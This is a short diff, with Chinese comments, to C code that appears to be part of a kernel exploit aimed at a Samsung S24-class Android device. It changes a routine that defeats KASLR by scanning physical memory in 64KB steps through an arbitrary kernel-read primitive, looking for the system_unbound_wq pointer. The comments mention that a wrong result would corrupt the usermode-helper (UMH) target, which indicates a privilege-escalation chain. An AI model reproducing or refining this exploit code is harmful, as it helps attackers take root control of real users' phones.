@@ -3055,8 +3055,16 @@ static unsigned long long rms_find_kphys(int fd, unsigned char *page,
     unsigned long long p, wq, pwq, pool, wqval;
     int hits = 0;
 
-    for (p = 0x80000000ULL; p < 0xd0000000ULL; p += 0x200000ULL)
+    /*
+     * 候选物理基址以 64KB 为步长（S24 KASLR slide 实测 64KB 对齐，如
+     * 0x30000/0x1b0000；不是 2MB 对齐）。system_unbound_wq 指针本身位于
+     * .data 偏移 delta 处，物理地址 = 基址 + delta；旧代码只扫 2MB 对齐的
+     * 物理地址且读 p 本身，读不到 wq，或误命中假候选后把 UMH 写坏。
+     */
+    for (unsigned long long base = 0x80000000ULL; base < 0xd0000000ULL;
+         base += 0x10000ULL)
     {
+        p = base + delta;
         if (user_pipe_read(fd, page, LINEAR_MAP_BASE + p, &wq, 8) != 8)
             continue;
         if (wq < LINEAR_MAP_BASE || wq >= 0xffffffc000000000ULL || (wq & 7))
@@ -3082,7 +3090,7 @@ static unsigned long long rms_find_kphys(int fd, unsigned char *page,
             logf("[!] phys base scan: multiple candidates, keeping first\n");
         if (hits == 1)
         {
-            g_kphys_base = p - delta;
+            g_kphys_base = base;
             logf("[+] phys base scan p=%#llx base=%#llx wq=%#llx pwq=%#llx "
                  "pool=%#llx\n", p, g_kphys_base, wq, pwq, pool);
         }
